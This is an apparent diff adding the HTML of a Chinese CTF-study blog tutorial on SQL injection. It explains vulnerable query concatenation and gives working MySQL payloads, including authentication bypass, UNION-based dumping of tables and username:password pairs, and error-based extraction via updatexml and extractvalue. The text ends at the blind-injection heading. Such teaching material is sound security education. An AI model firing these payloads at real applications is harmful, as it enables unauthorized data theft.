@@ -1,0 +1,919 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>SQL注入（更新中） | 承吾之志 战至顶峰</title><meta name="author" content="Astronomia001"><meta name="copyright" content="Astronomia001"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="前言 SQL 注入（SQL Injection）是一种针对数据库应用的攻击技术。它的本质不是“输入里出现了 select 或单引号”，而是应用程序把用户可控的数据当成了 SQL 代码的一部分来拼接和执行。 例如，一个存在问题的登录查询可能写成： 1$sql &#x3D; &quot;SELECT * FROM users WHERE username &#x3D; &amp;#x27;$username&amp;#x27; AND">
+<meta property="og:type" content="article">
+<meta property="og:title" content="SQL注入（更新中）">
+<meta property="og:url" content="http://astronomia001.github.io/2024/08/13/SQL%E6%B3%A8%E5%85%A5/index.html">
+<meta property="og:site_name" content="承吾之志 战至顶峰">
+<meta property="og:description" content="前言 SQL 注入（SQL Injection）是一种针对数据库应用的攻击技术。它的本质不是“输入里出现了 select 或单引号”，而是应用程序把用户可控的数据当成了 SQL 代码的一部分来拼接和执行。 例如，一个存在问题的登录查询可能写成： 1$sql &#x3D; &quot;SELECT * FROM users WHERE username &#x3D; &amp;#x27;$username&amp;#x27; AND">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://astronomia001.github.io/img/konami2026ending.jpg">
+<meta property="article:published_time" content="2024-08-13T15:12:17.000Z">
+<meta property="article:modified_time" content="2026-12-28T04:50:19.696Z">
+<meta property="article:author" content="Astronomia001">
+<meta property="article:tag" content="CTF">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://astronomia001.github.io/img/konami2026ending.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "SQL注入（更新中）",
+  "url": "http://astronomia001.github.io/2024/08/13/SQL%E6%B3%A8%E5%85%A5/",
+  "image": "http://astronomia001.github.io/img/konami2026ending.jpg",
+  "datePublished": "2024-08-13T15:12:17.000Z",
+  "dateModified": "2026-12-28T04:50:19.696Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Astronomia001",
+      "url": "http://Astronomia001.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/konami.png"><link rel="canonical" href="http://astronomia001.github.io/2024/08/13/SQL%E6%B3%A8%E5%85%A5/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":true,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'SQL注入（更新中）',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><!-- hexo injector head_end start -->
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.12.0/dist/katex.min.css">
+
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/hexo-math@4.0.0/dist/style.css">
+<!-- hexo injector head_end end --><meta name="generator" content="Hexo 6.3.0"><link href="https://cdn.bootcss.com/KaTeX/0.11.1/katex.min.css" rel="stylesheet" /></head><body><div class="bg-animation" id="web_bg" style="background-image: url(https://i.loli.net/2019/09/09/5oDRkWVKctx2b6A.png);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/konami2026ending.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">18</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">5</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">2</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 时间轴</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><span class="site-page group"><i class="fa-fw fa fa-heartbeat"></i><span> 清单</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/music/"><i class="fa-fw fas fa-music"></i><span> 音乐</span></a></li><li><a class="site-page child" href="/movies/"><i class="fa-fw fas fa-video"></i><span> 电影</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/img/top_img.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/konami.png" alt="Logo"><span class="site-name">承吾之志 战至顶峰</span></a><a class="nav-page-title" href="/"><span class="site-name">SQL注入（更新中）</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 时间轴</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><span class="site-page group"><i class="fa-fw fa fa-heartbeat"></i><span> 清单</span><i class="fas fa-chevron-down"></i></span><ul class="menus_item_child"><li><a class="site-page child" href="/music/"><i class="fa-fw fas fa-music"></i><span> 音乐</span></a></li><li><a class="site-page child" href="/movies/"><i class="fa-fw fas fa-video"></i><span> 电影</span></a></li></ul></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">SQL注入（更新中）</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2024-08-13T15:12:17.000Z" title="发表于 2024-08-13 23:12:17">2024-08-13</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-28T04:50:19.696Z" title="更新于 2026-12-28 12:50:19">2026-12-28</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF-study/">CTF study</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2><span id="前言"> 前言</span></h2>
+<p>SQL 注入（SQL Injection）是一种针对数据库应用的攻击技术。它的本质不是“输入里出现了 <code>select</code> 或单引号”，而是应用程序把<strong>用户可控的数据</strong>当成了 <strong>SQL 代码的一部分</strong>来拼接和执行。</p>
+<p>例如，一个存在问题的登录查询可能写成：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT * FROM users WHERE username = &#x27;<span class="subst">$username</span>&#x27; AND password = &#x27;<span class="subst">$password</span>&#x27;&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>如果用户名输入 <code>admin' -- </code>（<code>--</code> 后面有一个空格），实际 SQL 就可能变成：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="operator">*</span> <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username <span class="operator">=</span> <span class="string">&#x27;admin&#x27;</span> <span class="comment">-- &#x27; AND password = &#x27;&#x27;</span></span><br></pre></td></tr></table></figure>
+<p>密码条件被注释掉，攻击者无需知道密码就可能通过认证。MySQL 中 <code>--</code> 后必须跟空白或控制字符才构成注释，因此实际 payload 经常写成 <code>-- -</code>、<code>--+</code>，或者改用 <code>#</code>。</p>
+<p>SQL 注入会影响数据的机密性、完整性和可用性；如果数据库账号权限过高，还可能借助文件读写、扩展功能或数据库自带命令进一步影响服务器。下面从基础语法、手工流程、常见类型、绕过、工具和防御几个方面整理 CTF 中常见的 SQL 注入知识。</p>
+<blockquote>
+<p>本文所有测试方法只适用于本地实验、CTF 靶场和已获授权的安全测试环境。</p>
+</blockquote>
+<h2><span id="一-sql-注入基础"> 一、SQL 注入基础</span></h2>
+<h3><span id="11-漏洞形成的原因"> 1.1 漏洞形成的原因</span></h3>
+<p>一个典型漏洞代码如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$id</span> = <span class="variable">$_GET</span>[<span class="string">&#x27;id&#x27;</span>];</span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT * FROM users WHERE id = &#x27;<span class="subst">$id</span>&#x27;&quot;</span>;</span><br><span class="line"><span class="variable">$result</span> = <span class="title function_ invoke__">mysqli_query</span>(<span class="variable">$conn</span>, <span class="variable">$sql</span>);</span><br></pre></td></tr></table></figure>
+<p>这里的 <code>$id</code> 没有作为“值”绑定到查询中，而是直接拼进了 SQL 语句。只要输入中带有能改变语法的字符，查询的语义就会发生变化。</p>
+<p>常见成因包括：</p>
+<ul>
+<li>直接拼接 GET、POST、Cookie、Header 或 JSON 参数；</li>
+<li>在 <code>ORDER BY</code>、<code>LIMIT</code>、表名、列名等不能使用普通占位符的位置拼接用户输入；</li>
+<li>使用了 <code>whereRaw()</code>、<code>orderByRaw()</code>、<code>DB::raw()</code> 等 ORM 原生片段；</li>
+<li>MyBatis 等框架中使用 <code>$&#123;&#125;</code> 而不是安全的参数绑定；</li>
+<li>把已经存入数据库的恶意数据在后续查询中再次拼接，形成二次注入；</li>
+<li>过滤只做关键词黑名单，没有改变“数据被当成代码”的根因。</li>
+</ul>
+<h3><span id="12-常见输入入口"> 1.2 常见输入入口</span></h3>
+<p>SQL 注入不一定发生在 URL 的 <code>id</code> 上。CTF 中需要检查的位置包括：</p>
+<ul>
+<li>查询参数与 POST 表单；</li>
+<li>JSON、XML 请求体；</li>
+<li>Cookie、<code>User-Agent</code>、<code>Referer</code>、<code>X-Forwarded-For</code> 等请求头；</li>
+<li>上传文件的文件名、类型、元数据；</li>
+<li>注册、登录、搜索、排序、分页、个人资料等业务流程；</li>
+<li>登录后才会触发的后台查询、定时任务、日志统计等“二次使用”位置。</li>
+</ul>
+<p>按 SQL 语句中的位置，可分为：</p>
+<table>
+<thead>
+<tr>
+<th>位置</th>
+<th>常见形式</th>
+<th>注意点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>WHERE 数字</td>
+<td><code>WHERE id = $id</code></td>
+<td>不需要闭合引号，但仍需处理后续语法</td>
+</tr>
+<tr>
+<td>WHERE 字符串</td>
+<td><code>WHERE username = '$name'</code></td>
+<td>需要闭合单引号或双引号</td>
+</tr>
+<tr>
+<td>LIKE 搜索</td>
+<td><code>WHERE title LIKE '%$keyword%'</code></td>
+<td>需要处理 <code>%</code> 和引号</td>
+</tr>
+<tr>
+<td>ORDER BY</td>
+<td><code>ORDER BY $sort</code></td>
+<td>表名、列名、排序方向不能直接绑定占位符</td>
+</tr>
+<tr>
+<td>LIMIT</td>
+<td><code>LIMIT $offset, $count</code></td>
+<td>常见于分页参数</td>
+</tr>
+<tr>
+<td>INSERT/UPDATE</td>
+<td><code>VALUES ('$name')</code></td>
+<td>可能没有回显，常用于二次注入或堆叠注入</td>
+</tr>
+<tr>
+<td>存储过程/原生 SQL</td>
+<td>字符串拼接后 <code>EXECUTE</code></td>
+<td>需单独审计动态 SQL</td>
+</tr>
+</tbody>
+</table>
+<h3><span id="13-判断注入点"> 1.3 判断注入点</span></h3>
+<p>不同数据库、不同参数类型的判断方法略有差异，但基本思路是“构造真条件和假条件，观察响应是否变化”。</p>
+<p><strong>字符型</strong>可以尝试：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="string">&#x27; AND &#x27;</span><span class="number">1</span><span class="string">&#x27;=&#x27;</span><span class="number">1</span></span><br><span class="line"><span class="string">&#x27; AND &#x27;</span><span class="number">1</span><span class="string">&#x27;=&#x27;</span><span class="number">2</span></span><br></pre></td></tr></table></figure>
+<p>如果前者返回正常内容、后者返回空内容或不同页面，说明输入进入了 SQL 的字符串上下文。也可以先输入一个单引号，看是否出现 SQL 语法错误。</p>
+<p><strong>数字型</strong>可以尝试：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="number">1</span> <span class="keyword">AND</span> <span class="number">1</span><span class="operator">=</span><span class="number">1</span></span><br><span class="line"><span class="number">1</span> <span class="keyword">AND</span> <span class="number">1</span><span class="operator">=</span><span class="number">2</span></span><br></pre></td></tr></table></figure>
+<p>数字型不需要闭合引号，直接追加 <code>AND</code> 条件即可。</p>
+<p><strong>搜索型</strong>通常有 <code>%</code> 通配符：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="operator">%</span><span class="string">&#x27; AND &#x27;</span><span class="number">1</span><span class="string">&#x27;=&#x27;</span><span class="number">1</span><span class="comment">-- -</span></span><br></pre></td></tr></table></figure>
+<p>如果页面没有回显、只返回真假或延迟，就需要进一步判断布尔盲注、时间盲注或报错注入是否可行。测试时尽量使用当前页面已有的条件，不要一上来就使用高负载函数。</p>
+<h3><span id="14-闭合与注释"> 1.4 闭合与注释</span></h3>
+<p>注入的第一步通常是“让原 SQL 合法，并切断剩余部分”。</p>
+<p>常见注释写法：</p>
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>注释</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>MySQL</td>
+<td><code>#</code>、<code>-- </code>、<code>/* */</code></td>
+<td><code>--</code> 后必须跟空白或控制字符；<code>#</code> 到行尾结束</td>
+</tr>
+<tr>
+<td>SQL Server</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td>不支持 <code>#</code> 作为注释</td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td>不支持 <code>#</code> 作为注释</td>
+</tr>
+<tr>
+<td>Oracle</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td>不支持 <code>#</code> 作为注释</td>
+</tr>
+<tr>
+<td>SQLite</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td>不支持 <code>#</code> 作为注释</td>
+</tr>
+</tbody>
+</table>
+<p>举例：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">原语句：SELECT * FROM users WHERE id = &#x27;$id&#x27;</span><br><span class="line">输入：  -1&#x27; UNION SELECT 1,2,3-- -</span><br><span class="line">结果：  SELECT * FROM users WHERE id = &#x27;-1&#x27; UNION SELECT 1,2,3-- -&#x27;</span><br></pre></td></tr></table></figure>
+<p><code>-- -</code> 中，<code>--</code> 后有一个空格，后面的内容被注释。若通过 URL 传递，<code>#</code> 需要编码为 <code>%23</code>，空格常编码为 <code>%20</code> 或 <code>+</code>。</p>
+<p>需要根据上下文调整闭合方式：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">数字：   1 AND 1=2-- -</span><br><span class="line">单引号： &#x27; AND &#x27;1&#x27;=&#x27;2&#x27;-- -</span><br><span class="line">双引号： &quot; AND &quot;1&quot;=&quot;2&quot;-- -</span><br><span class="line">括号：   id=1) AND 1=2-- -</span><br></pre></td></tr></table></figure>
+<p>对于 <code>LIKE '%$keyword%'</code> 这样的查询，要先闭合 <code>%</code> 和引号，再处理尾部：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">keyword=test%&#x27; AND &#x27;1&#x27;=&#x27;1&#x27;-- -</span><br></pre></td></tr></table></figure>
+<h2><span id="二-手工注入流程以-mysql-为例"> 二、手工注入流程（以 MySQL 为例）</span></h2>
+<h3><span id="21-判断列数"> 2.1 判断列数</span></h3>
+<p>常见方法是使用 <code>ORDER BY</code> 递增数字：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; ORDER BY 1-- -</span></span><br><span class="line"><span class="string">?id=1&#x27;</span> <span class="keyword">ORDER</span> <span class="keyword">BY</span> <span class="number">2</span><span class="comment">-- -</span></span><br><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; ORDER BY 3-- -</span></span><br></pre></td></tr></table></figure>
+<p>当 <code>ORDER BY n</code> 正常而 <code>ORDER BY n+1</code> 报错时，说明查询结果的列数可能是 <code>n</code>。如果 <code>ORDER BY</code> 被过滤，可以改用联合查询逐步增加列数：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1-- -</span></span><br><span class="line"><span class="string">?id=-1&#x27;</span> <span class="keyword">UNION</span> <span class="keyword">SELECT</span> <span class="number">1</span>,<span class="number">2</span><span class="comment">-- -</span></span><br><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,2,3-- -</span></span><br></pre></td></tr></table></figure>
+<p>当列数匹配且类型兼容时，页面会返回联合查询的结果。用 <code>-1</code> 是为了让原查询没有匹配行，从而只显示后面的 <code>SELECT</code> 结果；如果查询已经存在联合查询，需要注意括号和列类型。</p>
+<h3><span id="22-联合查询获取数据"> 2.2 联合查询获取数据</span></h3>
+<p>假设确认有 3 列，且第 2 列会显示在页面上，可以先查看当前数据库和版本：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,database(),version()-- -</span></span><br></pre></td></tr></table></figure>
+<p>读取当前数据库中的表名：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,group_concat(table_name),3</span></span><br><span class="line"><span class="string">FROM information_schema.tables</span></span><br><span class="line"><span class="string">WHERE table_schema=database()-- -</span></span><br></pre></td></tr></table></figure>
+<p>读取 <code>users</code> 表的列名：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,group_concat(column_name),3</span></span><br><span class="line"><span class="string">FROM information_schema.columns</span></span><br><span class="line"><span class="string">WHERE table_schema=database() AND table_name=&#x27;</span>users<span class="string">&#x27;-- -</span></span><br></pre></td></tr></table></figure>
+<p>读取用户名和密码：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">-1</span><span class="string">&#x27; UNION SELECT 1,group_concat(username,0x3a,password),3 FROM users-- -</span></span><br></pre></td></tr></table></figure>
+<p>其中：</p>
+<ul>
+<li><code>0x3a</code> 是冒号的十六进制表示；</li>
+<li><code>group_concat()</code> 默认可能受 <code>group_concat_max_len</code> 限制（默认值常见为 1024 字节），数据过长时要用 <code>substring()</code>、<code>limit</code> 分段；</li>
+<li><code>union select</code> 要求两边列数相同，对应列的数据类型也要能够兼容；</li>
+<li>不需要显示的位置可以用 <code>NULL</code>、数字等占位；</li>
+<li>如果 <code>database()</code> 为空或不符合预期，可以尝试 <code>schema()</code>、<code>version()</code>、<code>user()</code>、<code>@@version</code> 等。</li>
+</ul>
+<h3><span id="23-常用函数"> 2.3 常用函数</span></h3>
+<table>
+<thead>
+<tr>
+<th>函数/表达式</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>database()</code></td>
+<td>当前数据库名</td>
+</tr>
+<tr>
+<td><code>version()</code>、<code>@@version</code></td>
+<td>MySQL/MariaDB 版本</td>
+</tr>
+<tr>
+<td><code>user()</code>、<code>current_user()</code></td>
+<td>当前数据库用户</td>
+</tr>
+<tr>
+<td><code>@@datadir</code></td>
+<td>数据目录</td>
+</tr>
+<tr>
+<td><code>@@hostname</code></td>
+<td>数据库主机名</td>
+</tr>
+<tr>
+<td><code>concat(a,b)</code></td>
+<td>拼接字符串</td>
+</tr>
+<tr>
+<td><code>group_concat(expr)</code></td>
+<td>将多行合并成一个字符串</td>
+</tr>
+<tr>
+<td><code>substr(str,pos,len)</code>、<code>mid()</code>、<code>substring()</code></td>
+<td>截取字符串，位置从 1 开始</td>
+</tr>
+<tr>
+<td><code>ascii(str)</code>、<code>ord(str)</code></td>
+<td>取左侧字符的 ASCII 值</td>
+</tr>
+<tr>
+<td><code>length(str)</code></td>
+<td>字符串的字节长度</td>
+</tr>
+<tr>
+<td><code>hex(str)</code>、<code>unhex(str)</code></td>
+<td>十六进制转换，常用于处理二进制或引号</td>
+</tr>
+<tr>
+<td><code>char(97,100,109,105,110)</code></td>
+<td>用 ASCII 码构造字符串</td>
+</tr>
+<tr>
+<td><code>if(cond,a,b)</code>、<code>case when ...</code></td>
+<td>条件表达式，常用于盲注</td>
+</tr>
+<tr>
+<td><code>sleep(n)</code>、<code>benchmark(n,expr)</code></td>
+<td>延时函数，常用于时间盲注</td>
+</tr>
+<tr>
+<td><code>load_file(path)</code></td>
+<td>读取服务器上的文件</td>
+</tr>
+<tr>
+<td><code>updatexml()</code>、<code>extractvalue()</code></td>
+<td>MySQL/MariaDB 中可用于报错注入的 XML 函数</td>
+</tr>
+<tr>
+<td><code>@@secure_file_priv</code></td>
+<td>查看文件导入导出限制，也可以使用 <code>SHOW VARIABLES</code></td>
+</tr>
+</tbody>
+</table>
+<h2><span id="三-常见注入类型"> 三、常见注入类型</span></h2>
+<h3><span id="31-报错注入"> 3.1 报错注入</span></h3>
+<p>当页面会显示数据库错误信息时，可以让数据库把查询结果拼进一个错误中。MySQL/MariaDB 中常见的是 <code>updatexml()</code> 和 <code>extractvalue()</code>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND updatexml(1,concat(0x7e,(SELECT database()),0x7e),1)-- -</span></span><br></pre></td></tr></table></figure>
+<p>页面可能显示：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">XPATH syntax error: &#x27;~security~&#x27;</span><br></pre></td></tr></table></figure>
+<p>使用 <code>extractvalue()</code>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND extractvalue(1,concat(0x7e,(SELECT group_concat(table_name)</span></span><br><span class="line"><span class="string">FROM information_schema.tables WHERE table_schema=database()),0x7e))-- -</span></span><br></pre></td></tr></table></figure>
+<p>返回内容可能被截断，因此要分段读取：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND updatexml(1,concat(0x7e,substr((SELECT database()),1,16),0x7e),1)-- -</span></span><br></pre></td></tr></table></figure>
+<p>另一个常见思路是利用 <code>GROUP BY</code> 的重复键错误：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">?id<span class="operator">=</span><span class="number">1</span><span class="string">&#x27; AND (SELECT 1 FROM</span></span><br><span class="line"><span class="string">  (SELECT COUNT(*),CONCAT((SELECT database()),FLOOR(RAND(0)*2))x</span></span><br><span class="line"><span class="string">   FROM information_schema.tables GROUP BY x)a)-- -</span></span><br></pre></td></tr></table></figure>
+<p>可能得到类似 <code>Duplicate entry 'security1' for key 'group_key'</code> 的错误。<code>floor(rand(0)*2)</code> 的结果受 MySQL 优化器、版本和数据量影响，实际题目中并不稳定，所以优先尝试 <code>updatexml()</code>、<code>extractvalue()</code> 等更直观的方式。</p>
+<p>报错注入的前提是：</p>
+<ul>
+<li>页面或接口确实返回数据库错误信息；</li>
+<li>相关函数没有被禁用或被 WAF 过滤；</li>
+<li>查询语句能执行到注入的条件表达式。</li>
+</ul>
+<p>如果报错内容被隐藏在日志里，可以考虑布尔盲注或时间盲注。</p>
+<h3><span id="32-布尔盲注"> 3.2 布尔盲注</span></h3>
